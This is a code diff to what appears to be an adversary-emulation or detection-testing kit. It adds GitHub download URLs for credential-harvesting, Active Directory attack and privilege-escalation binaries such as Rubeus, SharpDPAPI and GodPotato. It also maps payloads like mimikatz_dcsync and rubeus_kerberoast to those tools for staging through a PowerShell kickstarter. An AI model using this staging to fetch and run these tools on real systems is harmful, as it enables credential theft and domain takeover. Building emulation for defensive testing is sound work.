@@ -92,6 +92,42 @@ EXTRA_TOOLS = [
      "file": "winPEASx64.exe",
      "url": "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASx64.exe",
      "member": ""},
+    # Tranche-8 credential-harvest / AD / privilege-escalation tools (activities.py
+    # payloads sharpdpapi, sharpchrome, rubeus, sharphound, certify, whisker,
+    # printspoofer, godpotato). Direct GitHub raw/release binaries; quarantining one
+    # on download is itself a detection and staging is non-fatal.
+    {"name": "sharpdpapi",
+     "file": "SharpDPAPI.exe",
+     "url": "https://raw.githubusercontent.com/r3motecontrol/Ghostpack-CompiledBinaries/master/SharpDPAPI.exe",
+     "member": ""},
+    {"name": "sharpchrome",
+     "file": "SharpChrome.exe",
+     "url": "https://raw.githubusercontent.com/r3motecontrol/Ghostpack-CompiledBinaries/master/SharpChrome.exe",
+     "member": ""},
+    {"name": "rubeus",
+     "file": "Rubeus.exe",
+     "url": "https://raw.githubusercontent.com/r3motecontrol/Ghostpack-CompiledBinaries/master/Rubeus.exe",
+     "member": ""},
+    {"name": "sharphound",
+     "file": "SharpHound.exe",
+     "url": "https://github.com/SpecterOps/SharpHound/releases/download/v2.18.0/SharpHound_v2.18.0_windows_x86.zip",
+     "member": "SharpHound.exe"},
+    {"name": "certify",
+     "file": "Certify.exe",
+     "url": "https://raw.githubusercontent.com/r3motecontrol/Ghostpack-CompiledBinaries/master/Certify.exe",
+     "member": ""},
+    {"name": "whisker",
+     "file": "Whisker.exe",
+     "url": "https://raw.githubusercontent.com/Flangvik/SharpCollection/master/NetFramework_4.7_x64/Whisker.exe",
+     "member": ""},
+    {"name": "printspoofer",
+     "file": "PrintSpoofer64.exe",
+     "url": "https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe",
+     "member": ""},
+    {"name": "godpotato",
+     "file": "GodPotato-NET4.exe",
+     "url": "https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe",
+     "member": ""},
 ]
 
 # Token substitution (NOT str.format -- PowerShell is full of { } and $).
@@ -229,6 +265,19 @@ function Stage-Tools($builtins) {
         'archive_collected' = '7zr'
         'plink_auth'        = 'plink'
         'winpeas_recon'     = 'winpeas'
+        'mimikatz'          = 'mimikatz'
+        'lazagne'           = 'lazagne'
+        'sharpdpapi'        = 'sharpdpapi'
+        'sharpchrome'       = 'sharpchrome'
+        'sharphound_recon'  = 'sharphound'
+        'rubeus_kerberoast' = 'rubeus'
+        'rubeus_asreproast' = 'rubeus'
+        'rubeus_ticket'     = 'rubeus'
+        'mimikatz_dcsync'   = 'mimikatz'
+        'whisker_shadow_cred' = 'whisker'
+        'certify_adcs'      = 'certify'
+        'printspoofer_token' = 'printspoofer'
+        'godpotato_token'   = 'godpotato'
     }
     $want = @()
     foreach ($b in $builtins) { if ($payloadTools.ContainsKey($b)) { $want += $payloadTools[$b] } }
@@ -481,8 +530,9 @@ def render_kickstarter(*, console_url: str, console_ip: str, token: str = "",
     if extra_tools is None:
         extra_tools = EXTRA_TOOLS
     extra_ps = ", ".join(
-        "@{{name={0};file={1};url={2};member={3}}}".format(
-            _q(t.get("name")), _q(t.get("file")), _q(t.get("url")), _q(t.get("member") or ""))
+        "@{{name={0};file={1};url={2};member={3};dir={4}}}".format(
+            _q(t.get("name")), _q(t.get("file")), _q(t.get("url")),
+            _q(t.get("member") or ""), _q(t.get("dir") or ""))
         for t in extra_tools if t.get("file"))
 
     out = _TEMPLATE
